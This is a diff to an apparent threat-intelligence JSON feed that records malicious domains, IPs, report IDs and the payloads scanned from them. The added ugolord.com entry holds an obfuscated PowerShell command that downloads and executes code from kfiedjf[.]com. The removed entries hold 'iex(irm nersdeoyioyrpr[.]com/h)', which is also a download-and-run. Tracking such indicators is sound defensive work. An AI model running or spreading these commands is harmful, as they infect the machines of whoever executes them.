@@ -1,5 +1,23 @@
 [
   {
+    "UrlDomain": "ugolord.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "104.21.53.114"
+    ],
+    "Related": [
+      {
+        "Value": "kfiedjf.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell \"function env { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = env(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf[.]com/CQi1` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); env $d.Content\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxruh8sv05790omlq5y6p7uf",
+    "ScannedAt": "2026-12-17T17:40:06.823000+00:00"
+  },
+  {
     "UrlDomain": "uskylimited.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -2590,49 +2608,5 @@
     ],
     "ReportId": "cmxp1hikr17rm0omlt3z93gjd",
     "ScannedAt": "2026-12-15T18:32:58.251000+00:00"
-  },
-  {
-    "UrlDomain": "architecturaldraftingindia.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
-    "ResolvedDownloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxp01r5j17mq0omlx77ikgzl",
-    "ScannedAt": "2026-12-15T17:52:43.053000+00:00"
-  },
-  {
-    "UrlDomain": "apknetic.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
-    "ResolvedDownloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxp01qrh17mp0oml68xntb5u",
-    "ScannedAt": "2026-12-15T17:52:42.499000+00:00"
   }
 ]
